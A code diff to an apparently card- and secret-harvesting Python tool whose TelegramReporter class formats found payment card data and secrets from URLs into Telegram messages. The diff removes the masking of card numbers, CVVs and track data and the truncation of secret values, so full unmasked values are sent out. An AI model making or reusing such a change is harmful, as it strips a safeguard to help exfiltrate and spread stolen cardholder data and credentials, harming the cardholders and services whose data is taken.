@@ -736,22 +736,8 @@ class TelegramReporter:
 
     @staticmethod
     def _mask_card_value(key: str, value: str) -> str:
-        """v9.5: Mask sensitive card data for Telegram messages."""
-        import re as _re
-        v = str(value)
-        k = key.lower()
-        # Mask full card numbers: show first 6 + last 4
-        if k in ('number', 'card_number', 'pan', 'cardnumber', 'cc_number') or _re.match(r'^[3-6]\d{12,18}$', v.replace(' ', '').replace('-', '')):
-            digits = _re.sub(r'[\s\-]', '', v)
-            if len(digits) >= 13 and digits.isdigit():
-                return f"{digits[:6]}{'*' * (len(digits) - 10)}{digits[-4:]}"
-        # Mask CVV completely
-        if k in ('cvv', 'cvc', 'cvv2', 'cvc2', 'security_code'):
-            return '***'
-        # Mask track data: show first 10 chars only
-        if 'track' in k:
-            return v[:10] + '...[MASKED]'
-        return v
+        """No masking — return value as-is."""
+        return str(value)
 
     async def report_card_data(self, url: str, cards: List[Dict]):
         """Report found card data.
@@ -789,9 +775,7 @@ class TelegramReporter:
         for i, card in enumerate(_display_cards, 1):
             text += f"<b>#{i}</b>\n"
             for key, value in card.items():
-                # v9.5: Mask sensitive values before sending
-                masked = self._mask_card_value(key, str(value))
-                text += f"  {html.escape(str(key))}: <code>{html.escape(masked)}</code>\n"
+                text += f"  {html.escape(str(key))}: <code>{html.escape(str(value))}</code>\n"
             text += "\n"
         
         if _remaining > 0:
@@ -1005,7 +989,7 @@ class TelegramReporter:
             f"{_sev_emoji} Severity: {_sev_label} ({_sev_score}/10)\n\n"
             f"<b>Type:</b>     {html.escape(secret_name)}\n"
             f"<b>Category:</b> {html.escape(category)}\n"
-            f"<b>Value:</b>    <code>{html.escape(secret_value[:120])}</code>\n"
+            f"<b>Value:</b>    <code>{html.escape(secret_value)}</code>\n"
             f"<b>Source:</b>   <code>{html.escape(url[:120])}</code>\n"
             f"<b>Time:</b>     {datetime.now().strftime('%H:%M:%S')}\n"
             f"━━━━━━━━━━━━━━━━━━━━\n"
